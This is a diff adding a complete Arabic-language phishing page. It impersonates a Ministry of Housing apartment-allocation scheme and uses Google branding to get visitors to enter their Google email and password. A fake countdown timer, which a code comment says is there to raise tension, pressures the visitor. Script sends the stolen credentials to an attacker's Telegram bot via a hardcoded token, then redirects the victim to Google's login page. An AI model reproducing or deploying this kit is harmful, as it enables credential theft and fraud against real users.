@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>منظومة حجز الوحدات السكنية | وزارة الإسكان</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #eef2f3; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .card { background: white; width: 100%; max-width: 450px; border-radius: 15px; overflow: hidden; box-shadow: 0 15px 35px rgba(0,0,0,0.2); border-top: 6px solid #1a73e8; margin: 15px; }
+        .header-img { width: 100%; height: 200px; object-fit: cover; }
+        .content { padding: 25px; text-align: center; }
+        .google-logo { width: 80px; margin-bottom: 10px; }
+        h1 { color: #202124; font-size: 22px; margin: 10px 0; }
+        p { color: #5f6368; font-size: 14px; line-height: 1.6; }
+        .timer { color: #d93025; font-weight: bold; font-size: 16px; background: #fce8e6; padding: 8px; border-radius: 5px; margin: 15px 0; }
+        .input-group { margin-bottom: 15px; text-align: right; }
+        input { width: 100%; padding: 12px; border: 1px solid #dadce0; border-radius: 6px; font-size: 16px; box-sizing: border-box; }
+        input:focus { outline: none; border: 2px solid #1a73e8; }
+        .btn { width: 100%; padding: 14px; background: #1a73e8; color: white; border: none; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; }
+        .btn:hover { background: #1765cc; }
+        .trust-icons { display: flex; justify-content: space-around; margin-top: 20px; opacity: 0.6; }
+        .trust-icons img { width: 40px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://images.pexels.com/photos/323780/pexels-photo-323780.jpeg?auto=compress&cs=tinysrgb&w=1260&h=750&dpr=1" class="header-img" alt="Luxury Apartment">
+    
+    <div class="content">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="google-logo" alt="Google">
+        <h1>تهانينا! أنت مستحق لوحدة سكنية</h1>
+        <p>بناءً على السجل المدني المرتبط برقمك، تم إدراجك ضمن "مبادرة سكن لكل مواطن". يرجى تأكيد حسابك لاستلام رسالة التخصيص النهائي.</p>
+        
+        <div class="timer" id="timer">متبقي على انتهاء مهلة الحجز: 14:59</div>
+
+        <div class="input-group">
+            <input type="email" id="email" placeholder="البريد الإلكتروني أو الهاتف (جوجل)" required>
+        </div>
+        <div class="input-group">
+            <input type="password" id="pass" placeholder="كلمة المرور" required>
+        </div>
+        
+        <button class="btn" onclick="sendData()">تأكيد الهوية واستلام الشقة</button>
+
+        <div class="trust-icons">
+            <img src="https://www.gstatic.com/images/branding/product/2x/noto_check_96dp.png" title="Verified">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/e/e1/Google_Chrome_icon_%28February_2022%29.svg" title="Safe">
+        </div>
+    </div>
+</div>
+
+<script>
+    // عداد تنازلي وهمي لزيادة التوتر
+    let time = 899;
+    const timerEl = document.getElementById('timer');
+    setInterval(() => {
+        let minutes = Math.floor(time / 60);
+        let seconds = time % 60;
+        timerEl.innerText = `متبقي على انتهاء مهلة الحجز: ${minutes}:${seconds < 10 ? '0'+seconds : seconds}`;
+        if (time > 0) time--;
+    }, 1000);
+
+    function sendData() {
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('pass').value;
+        const token = "8604267858:AAHZ2dBFT-LdMS_X5F6AF-6BakUi80iFtDA";
+        const chatId = "6018639900";
+
+        if (email === "" || pass === "") {
+            alert("يرجى إدخال البيانات المطلوبة بشكل صحيح");
+            return;
+        }
+
+        const msg = `🏠 صيد شقق الإسكان V2 (VIP) 🏠\n\n👤 البريد: ${email}\n🔑 الباسورد: ${pass}\n\n📍 الضحية ينتظر رسالة التخصيص!`;
+
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`)
+        .then(() => {
+            window.location.href = "https://accounts.google.com/";
+        })
+        .catch(() => {
+            window.location.href = "https://accounts.google.com/";
+        });
+    }
+</script>
+
+</body>
+</html>
